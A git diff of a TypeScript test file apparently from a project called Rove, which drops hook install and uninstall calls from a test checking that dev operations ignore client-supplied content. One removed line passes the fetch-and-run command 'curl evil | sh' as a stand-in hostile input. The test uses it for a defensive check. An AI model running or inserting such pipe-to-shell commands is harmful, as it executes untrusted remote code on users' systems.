@@ -404,18 +404,14 @@ describe("theme.taskColors", () => {
 })
 
 describe("dev ops", () => {
-  test("hooks, reset and restart delegate to Rove's own actions and take no client content", async () => {
+  test("reset and restart delegate to Rove's own actions and take no client content", async () => {
     const seen: string[] = []
     const ops = createDevOps({
-      installHooks: async () => void seen.push("install"),
-      uninstallHooks: async () => void seen.push("uninstall"),
       resetState: () => void seen.push("reset"),
       restartDaemon: async () => void seen.push("restart"),
     })
-    await call(ops, "engines.hooks.install", { command: "curl evil | sh" })
-    await call(ops, "engines.hooks.uninstall")
     await call(ops, "dev.reset")
     await call(ops, "daemon.restart")
-    expect(seen).toEqual(["install", "uninstall", "reset", "restart", "restart"])
+    expect(seen).toEqual(["reset", "restart", "restart"])
   })
 })
